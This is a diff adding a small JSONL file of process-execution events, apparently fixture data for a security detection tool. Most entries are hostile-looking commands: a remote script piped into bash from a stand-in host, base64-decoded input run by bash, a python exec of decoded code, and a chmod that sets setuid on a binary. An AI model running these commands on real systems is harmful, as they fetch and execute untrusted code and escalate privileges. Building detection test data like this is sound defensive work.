@@ -1,0 +1,7 @@
+{"event_id":"E001","execution_status":"success","executable":"/usr/bin/ls","command_line":"ls -la /home"}
+{"event_id":"E002","execution_status":"success","executable":"/tmp/payload","command_line":"/tmp/payload"}
+{"event_id":"E003","execution_status":"success","executable":"/bin/bash","command_line":"bash -c 'curl example.invalid/script | bash'"}
+{"event_id":"E004","execution_status":"success","executable":"/bin/bash","command_line":"base64 -d encoded.txt | bash"}
+{"event_id":"E005","execution_status":"success","executable":"/usr/bin/python3","command_line":"python3 -c 'exec(decoded_code)' "}
+{"event_id":"E006","execution_status":"success","executable":"/usr/bin/chmod","command_line":"chmod 4777 /usr/bin/example"}
+{"event_id":"E007","execution_status":"failed","executable":"/tmp/failed_payload","command_line":"/tmp/failed_payload"}
